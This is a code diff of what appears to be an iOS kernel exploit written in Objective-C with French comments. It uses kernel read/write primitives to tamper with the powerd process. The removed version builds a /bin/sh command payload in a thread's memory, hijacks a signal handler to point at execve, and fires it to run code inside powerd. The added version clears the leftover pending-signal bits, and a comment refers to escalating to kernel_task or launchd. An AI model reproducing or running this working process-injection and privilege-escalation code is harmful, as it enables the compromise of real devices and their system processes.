@@ -1938,7 +1938,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v187 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v188 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2014,28 +2014,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S25 (v187): injection via /bin/sh =====
+        // ===== S26 (v188): nettoyage du signal en attente dans powerd =====
         //
-        // v186 : execve de notre binaire echoue -- le sandbox de powerd
-        // n'autorise probablement pas /private/var/containers/Bundle/...
+        // v187 : le signal n'a pas ete livre (le bit de uu_siglist est reste
+        // arme a 0x40000000).  Avec ps_sigact[31] remis a 0, ce signal en
+        // attente tuerait powerd s'il etait livre un jour.  On le nettoie.
         //
-        // On vise donc un executable que powerd peut deja lire : /bin/sh, avec
-        // la commande dans la charge utile.  La commande ecrit la preuve dans
-        // le Documents de notre app, puis fait `exec /usr/libexec/powerd` :
-        // le processus redevient powerd, meme pid, meme uid.
-        //
-        // Si le sandbox interdit l'ecriture, sh sort et launchd relance powerd.
-        // Si execve echoue, le thread revient au code interrompu, comme en v184
-        // et v186 : powerd continue de tourner.
-        //
-        // Charge utile : /bin/sh a +0x00, "-c" a +0x20, la commande a +0x40
-        // (128 octets), le tableau argv a +0xC0.  28 qwords au total, pour rester
-        // sous la degradation de la session ANE (~76 operations).
-        //
-        // KRW_INJECT=1 : on injecte.  Sans : lecture seule.
+        // F2-B uniquement, et on relit apres chaque ecriture.
         {
-            const char *injEnv = getenv("KRW_INJECT");
-            int inject = injEnv ? atoi(injEnv) : 0;
             const char *pidEnv = getenv("KRW_TARGET_PID");
             int targetPid = pidEnv ? atoi(pidEnv) : 51;
 
@@ -2050,14 +2036,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 b1bOps++;
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S25_TARGET pid=%d ok=%d proc=%#llx nom=%s inject=%d ops=%d",
-                targetPid, ok, dp, comm, inject, b1bOps]];
-
-            NSString *docDir = NSSearchPathForDirectoriesInDomains(
-                NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-            NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
+                @"S26_TARGET pid=%d ok=%d proc=%#llx nom=%s ops=%d",
+                targetPid, ok, dp, comm, b1bOps]];
 
             if (ok && dp && safe(dp)) {
+                // ps_sigact[31] doit etre a 0
                 uint64_t actAddr = dp + 0x190 + 31 * 8;
                 uint64_t actNow = 0;
                 if (krw_kreadbuf(actAddr, &actNow, sizeof(actNow)) ==
@@ -2067,166 +2050,77 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         krw_kwrite64_f2b(actAddr, 0);
                         b1bOps++;
                     }
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S26_ACT ps_sigact31=%#llx -> 0 ops=%d",
+                        actNow, b1bOps]];
                 }
 
+                // p_sigcatch : on efface le bit 30
+                uint64_t w550 = 0;
+                if (krw_kreadbuf(dp + 0x550, &w550, sizeof(w550)) ==
+                    KRWStatusOK) {
+                    b1bOps++;
+                    uint64_t n550 = w550 & ~(uint64_t)0x40000000ULL;
+                    if (n550 != w550) {
+                        krw_kwrite64_f2b(dp + 0x550, n550);
+                        b1bOps++;
+                    }
+                    uint64_t back = 0;
+                    krw_kreadbuf(dp + 0x550, &back, sizeof(back));
+                    b1bOps++;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S26_CATCH avant=%#llx apres=%#llx ops=%d",
+                        w550, back, b1bOps]];
+                }
+
+                // uu_siglist de chaque thread : on efface le bit 30
                 uint64_t rawFirst = 0;
-                uint64_t tUthread = 0, tThread = 0, tSaved = 0, tNeon = 0;
-                uint32_t tState = 0, tSiglist = 0, tSigmask = 0;
-                uint64_t rawSp = 0;
                 if (krw_kreadbuf(dp + 0x90, &rawFirst, sizeof(rawFirst)) ==
                     KRWStatusOK) {
                     b1bOps++;
-                    tUthread = dec39(rawFirst);
-                    if (safe(tUthread)) {
-                        tThread = tUthread - 0x5d0;
-                        if (safe(tThread + 0x1f0)) {
-                            krw_kreadbuf(tThread + 0x1f0, &tState,
-                                         sizeof(tState));
+                    uint64_t cur = dec39(rawFirst);
+                    for (int i = 0; i < 6 && safe(cur) &&
+                         b1bOps < B1B_BUDGET - 8; i++) {
+                        uint64_t pair[2] = {0, 0};
+                        if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
+                            KRWStatusOK) {
                             b1bOps++;
-                        }
-                        uint64_t rawSaved = 0, rawNeon = 0;
-                        if (safe(tThread + 0x108)) {
-                            krw_kreadbuf(tThread + 0x108, &rawSaved,
-                                         sizeof(rawSaved));
-                            krw_kreadbuf(tThread + 0x118, &rawNeon,
-                                         sizeof(rawNeon));
-                            b1bOps += 2;
-                            tSaved = dec39(rawSaved);
-                            tNeon = dec39(rawNeon);
-                        }
-                        uint64_t sigw[2] = {0, 0};
-                        if (safe(tUthread + 0xf0) &&
-                            krw_kreadbuf(tUthread + 0xf0, sigw, sizeof(sigw)) ==
-                                KRWStatusOK) {
-                            b1bOps++;
-                            tSiglist =
-                                (uint32_t)((sigw[0] >> 32) & 0xffffffffULL);
-                            tSigmask =
-                                (uint32_t)((sigw[1] >> 32) & 0xffffffffULL);
-                        }
-                        if (safe(tSaved + 0x100)) {
-                            krw_kreadbuf(tSaved + 0x100, &rawSp, sizeof(rawSp));
-                            b1bOps++;
-                        }
-                    }
-                }
-                uint64_t userSP = rawSp & 0x7fffffffffULL;
-                uint64_t frameSP = (userSP - 0x3d0 - 0x80) & ~0xfULL;
-                uint64_t payloadAddr = frameSP + 0x1b0 + 16;
-                uint64_t argvAddr = payloadAddr + 0xC0;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S25_THREAD uthread=%#llx thread=%#llx etat=%#x "
-                    @"siglist=%#x sigmask=%#x saved=%#llx neon=%#llx "
-                    @"frameSP=%#llx charge=%#llx argv=%#llx ops=%d",
-                    tUthread, tThread, tState, tSiglist, tSigmask, tSaved,
-                    tNeon, frameSP, payloadAddr, argvAddr, b1bOps]];
-
-                BOOL canInject = inject && safe(tNeon) &&
-                    ((tNeon & 0xf) == 0) && ((tState & 0xff) == 0x1) &&
-                    (tSiglist == 0);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S25_READY canInject=%d ops=%d", canInject ? 1 : 0,
-                    b1bOps]];
-
-                if (canInject) {
-                    char cmd[160] = {0};
-                    snprintf(cmd, sizeof(cmd),
-                             "id > %s 2>&1;exec /usr/libexec/powerd",
-                             proofPath.UTF8String ?: "/private/var/tmp/x");
-                    size_t cmdLen = strlen(cmd);
-
-                    uint64_t payload[28];
-                    memset(payload, 0, sizeof(payload));
-                    memcpy(payload, "/bin/sh", 8);
-                    memcpy((uint8_t *)payload + 0x20, "-c", 3);
-                    if (cmdLen > 0x7e) cmdLen = 0x7e;
-                    memcpy((uint8_t *)payload + 0x40, cmd, cmdLen);
-                    uint64_t *argvArr =
-                        (uint64_t *)((uint8_t *)payload + 0xC0);
-                    argvArr[0] = payloadAddr;
-                    argvArr[1] = payloadAddr + 0x20;
-                    argvArr[2] = payloadAddr + 0x40;
-                    argvArr[3] = 0;
-
-                    int nW = 0;
-                    for (int k = 0; k < 28; k++) {
-                        if (krw_kwrite64_f2b(tNeon + 16 + (uint64_t)k * 8,
-                                             payload[k]) == KRWStatusOK) {
-                            nW++;
+                            break;
                         }
                         b1bOps++;
+                        uint64_t sigw = 0;
+                        if (krw_kreadbuf(cur + 0xf0, &sigw, sizeof(sigw)) ==
+                            KRWStatusOK) {
+                            b1bOps++;
+                            uint64_t cleaned =
+                                sigw & ~(0x40000000ULL << 32);
+                            if (cleaned != sigw) {
+                                krw_kwrite64_f2b(cur + 0xf0, cleaned);
+                                b1bOps++;
+                            }
+                            uint64_t back = 0;
+                            krw_kreadbuf(cur + 0xf0, &back, sizeof(back));
+                            b1bOps++;
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S26_SIGLIST i=%d uthread=%#llx "
+                                @"avant=%#llx apres=%#llx ops=%d",
+                                i, cur, sigw, back, b1bOps]];
+                        }
+                        uint64_t next = dec39(pair[0]);
+                        if (!next) break;
+                        cur = next;
                     }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S25_PAYLOAD cmd=%s longueur=%zu ecrits=%d/28 ops=%d",
-                        cmd, cmdLen, nW, b1bOps]];
-
-                    krw_kwrite64_f2b(tSaved + 0x08, payloadAddr);
-                    krw_kwrite64_f2b(tSaved + 0x10, argvAddr);
-                    b1bOps += 2;
-
-                    void *ex = dlsym(RTLD_DEFAULT, "execve");
-                    uint64_t exAddr = ((uint64_t)(uintptr_t)ex) &
-                        0x7fffffffffULL;
-                    uint64_t trampAddr = dp + 0x190 + 0x100 + 31 * 8;
-                    krw_kwrite64_f2b(actAddr, exAddr);
-                    krw_kwrite64_f2b(trampAddr, exAddr);
-                    b1bOps += 2;
-
-                    uint32_t bit = 1U << 30;
-                    uint64_t w548 = 0, w550 = 0;
-                    krw_kreadbuf(dp + 0x548, &w548, sizeof(w548));
-                    krw_kreadbuf(dp + 0x550, &w550, sizeof(w550));
-                    b1bOps += 2;
-                    krw_kwrite64_f2b(dp + 0x548,
-                                     w548 & ~((uint64_t)bit |
-                                              ((uint64_t)bit << 32)));
-                    krw_kwrite64_f2b(dp + 0x550, w550 | (uint64_t)bit);
-                    b1bOps += 2;
-
-                    uint64_t sigw2[2] = {0, 0};
-                    krw_kreadbuf(tUthread + 0xf0, sigw2, sizeof(sigw2));
-                    b1bOps++;
-                    krw_kwrite64_f2b(tUthread + 0xf0,
-                                     sigw2[0] | ((uint64_t)bit << 32));
-                    krw_kwrite64_f2b(tUthread + 0xf8,
-                                     sigw2[1] & ~((uint64_t)bit << 32));
-                    b1bOps += 2;
-
-                    uint64_t astBase = 0;
-                    krw_kreadbuf(tThread + 0x430, &astBase, sizeof(astBase));
-                    b1bOps++;
-                    krw_kwrite64_f2b(tThread + 0x430,
-                                     astBase | (0x80ULL << 32));
-                    b1bOps++;
-
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S25_FIRE execve=%#llx bit=%#x ops=%d",
-                        exAddr, bit, b1bOps]];
-                    usleep(3000000);
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S25_DONE ops=%d", b1bOps]];
                 }
-
-                NSString *content = nil;
-                if (proofPath) {
-                    content = [NSString stringWithContentsOfFile:proofPath
-                                                       encoding:NSUTF8StringEncoding
-                                                          error:nil];
-                }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S25_PROOF chemin=%@ present=%d contenu=%@",
-                    proofPath ?: @"?", content ? 1 : 0,
-                    content ?: @"(absent)"]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S25_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S26_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v187: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v188: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
